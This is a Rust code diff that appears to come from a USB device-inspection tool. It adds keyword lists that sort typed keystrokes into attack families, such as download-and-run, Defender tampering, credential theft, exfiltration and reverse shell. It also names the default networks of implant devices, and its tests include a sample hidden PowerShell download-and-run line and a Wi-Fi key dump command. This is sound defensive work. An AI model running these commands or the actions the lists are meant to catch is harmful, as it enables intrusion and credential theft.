@@ -262,6 +262,140 @@ fn brand_mismatch(r: &crate::device::report::DeviceReport, c: &CaptureView) -> O
     (usb != disk).then(|| format!("its USB strings say {usb}, its disk says {disk}"))
 }
 
+/// Families of keystroke-injection payloads a typed line belongs to.
+pub fn payload_signs(line: &str) -> Vec<&'static str> {
+    let l = line.to_lowercase();
+    const FAMILIES: [(&str, &[&str]); 8] = [
+        (
+            "hidden PowerShell",
+            &[
+                "-w hidden",
+                "-windowstyle hidden",
+                "-w h ",
+                "-nop ",
+                "-noni",
+                "-enc ",
+                "-encodedcommand",
+                "-ep bypass",
+                "executionpolicy bypass",
+            ],
+        ),
+        (
+            "download and run",
+            &[
+                "iex",
+                "invoke-expression",
+                "downloadstring",
+                "downloadfile",
+                "invoke-webrequest",
+                "iwr ",
+                "irm ",
+                "start-bitstransfer",
+                "certutil -urlcache",
+                "bitsadmin /transfer",
+                "mshta http",
+                "regsvr32 /i:http",
+                "rundll32 javascript:",
+                "| sh",
+                "|sh",
+                "| bash",
+                "|bash",
+            ],
+        ),
+        (
+            "Defender tampering",
+            &[
+                "set-mppreference",
+                "add-mppreference",
+                "disablerealtimemonitoring",
+            ],
+        ),
+        (
+            "persistence",
+            &[
+                "currentversion\\run",
+                "schtasks /create",
+                "net user /add",
+                "localgroup administrators",
+            ],
+        ),
+        (
+            "credential theft",
+            &[
+                "key=clear",
+                "cmdkey /list",
+                "reg save hklm\\sam",
+                "mimikatz",
+                "lsass",
+            ],
+        ),
+        (
+            "exfiltration",
+            &[
+                "discord.com/api/webhooks",
+                "pastebin.com",
+                "ngrok",
+                "transfer.sh",
+                "webhook.site",
+            ],
+        ),
+        (
+            "covering tracks",
+            &[
+                "historysavepath",
+                "clear-history",
+                "wevtutil cl",
+                "remove-item (get-psreadlineoption)",
+            ],
+        ),
+        (
+            "reverse shell",
+            &["/dev/tcp/", "nc -e", "ncat -e", "net.sockets.tcpclient"],
+        ),
+    ];
+    FAMILIES
+        .iter()
+        .filter(|(_, ws)| {
+            ws.iter().any(|w| {
+                if *w == "iex" {
+                    l.split(|c: char| !c.is_ascii_alphanumeric())
+                        .any(|t| t == "iex")
+                } else {
+                    l.contains(w)
+                }
+            })
+        })
+        .map(|(n, _)| *n)
+        .collect()
+}
+
+/// The default DHCP networks of known implants.
+fn implant_pool(text: &str) -> Option<&'static str> {
+    const POOLS: [(&str, &str); 5] = [
+        (
+            "172.16.64.",
+            "172.16.64.0/24, the Bash Bunny's default network",
+        ),
+        (
+            "172.16.42.",
+            "172.16.42.0/24, the WiFi Pineapple's default network",
+        ),
+        (
+            "from 172.16.0.1",
+            "an address from 172.16.0.1, P4wnP1's default",
+        ),
+        ("172.24.0.", "172.24.0.0/24, P4wnP1's Wi-Fi default network"),
+        (
+            "172.26.0.",
+            "172.26.0.0/24, P4wnP1's Bluetooth default network",
+        ),
+    ];
+    POOLS
+        .iter()
+        .find(|(k, _)| text.contains(k))
+        .map(|(_, n)| *n)
+}
+
 pub(crate) fn clean_text(s: &str, max: usize) -> String {
     let mut out = String::with_capacity(s.len().min(max));
     for (i, c) in s.chars().enumerate() {
@@ -414,6 +548,11 @@ pub struct CaptureView {
     pub odd_files: bool,
     pub shortcut_files: bool,
     pub hidden_dirs: bool,
+    /// The line being typed (plain characters), and what typed lines matched.
+    pub line: String,
+    pub payload: BTreeSet<&'static str>,
+    /// A known implant's DHCP network it handed out.
+    pub implant_net: Option<&'static str>,
     /// Units whose whole-stick Defender scan was asked for and has not answered yet.
     pub av_units_pending: std::collections::BTreeSet<u16>,
     /// Files sent to Defender by hand, not answered yet.
@@ -606,6 +745,8 @@ impl CaptureView {
 
     /// What it was seen doing, for the verdict.
     pub fn seen(&self) -> crate::device::risk::Seen {
+        let mut payload: BTreeSet<&'static str> = self.payload.clone();
+        payload.extend(payload_signs(&self.line));
         let has = |f: &str| self.net_flags.contains(f);
         let shortcut_over_hidden = self.shortcut_files && self.hidden_dirs;
         crate::device::risk::Seen {
@@ -630,6 +771,13 @@ impl CaptureView {
                 self.disks.iter().any(|d| {
                     d.unit == v.unit && d.blocks > 0 && v.start.saturating_add(v.sectors) > d.blocks
                 })
+            }),
+            payload: payload.into_iter().map(str::to_string).collect(),
+            implant_net: self.implant_net.map(str::to_string),
+            gadget_disk: self.disks.iter().any(|d| {
+                d.vendor.trim().eq_ignore_ascii_case("linux")
+                    && (d.product.contains("File-Stor Gadget")
+                        || d.product.contains("File-CD Gadget"))
             }),
             ..Default::default()
         }
@@ -751,6 +899,18 @@ impl CaptureView {
                 ];
                 if LAUNCH.contains(&text) && self.launchers.len() < 16 {
                     self.launchers.insert(text.to_string());
+                }
+                // What it typed, line by line, against payload families.
+                let mut ch = text.chars();
+                match (ch.next(), ch.next()) {
+                    (Some(c), None) if self.line.len() < 8192 => self.line.push(c),
+                    _ if text == "ENTER" || self.line.len() >= 8192 => {
+                        for sign in payload_signs(&self.line) {
+                            self.payload.insert(sign);
+                        }
+                        self.line.clear();
+                    }
+                    _ => {}
                 }
                 if self.typed.len() < MAX_TYPED_BYTES {
                     let mut ch = text.chars();
@@ -933,6 +1093,9 @@ impl CaptureView {
                     clean_text(f.next().unwrap_or(""), MAX_NET_CHARS),
                     f.next().unwrap_or(""),
                 );
+                if self.implant_net.is_none() {
+                    self.implant_net = implant_pool(&sum);
+                }
                 let flags: Vec<String> = flags
                     .split(',')
                     .map(clean_name)
@@ -1635,7 +1798,15 @@ impl Model {
             if other == mine {
                 continue;
             }
-            let who = format!("{} ({})", r.title, r.vid_pid());
+            let who = match r
+                .vid
+                .zip(r.pid)
+                .and_then(|(v, p)| crate::device::kind::bootloader(v, p))
+            {
+                // A board's bootloader hands over to its program, under another ID.
+                Some(b) => format!("{} ({}, {b})", r.title, r.vid_pid()),
+                None => format!("{} ({})", r.title, r.vid_pid()),
+            };
             if !d.present
                 && d.gone_tick.is_some_and(|t| now.saturating_sub(t) < 20_000)
                 && r.location.is_some()
@@ -2168,6 +2339,31 @@ impl Model {
             Event::CodeExhausted => {}
             Event::RunSelfTest | Event::ShowWindow | Event::Tray(_) | Event::Quit => {}
         }
+    }
+}
+
+#[cfg(test)]
+mod payload_tests {
+    #[test]
+    fn typed_payloads_and_implant_networks_are_named() {
+        let p = super::payload_signs(
+            "powershell -w hidden -nop iex(iwr https://x.invalid/y.ps1 -useb)",
+        );
+        assert!(
+            p.contains(&"hidden PowerShell") && p.contains(&"download and run"),
+            "{p:?}"
+        );
+        assert!(
+            super::payload_signs("netsh wlan show profile * key=clear")
+                .contains(&"credential theft")
+        );
+        assert!(super::payload_signs("notepad").is_empty());
+        assert!(
+            super::payload_signs("index.html").is_empty(),
+            "iex only as a word"
+        );
+        assert!(super::implant_pool("10.0.0.2 from 172.16.64.1").is_some());
+        assert!(super::implant_pool("192.168.1.20 from 192.168.1.1").is_none());
     }
 }
 
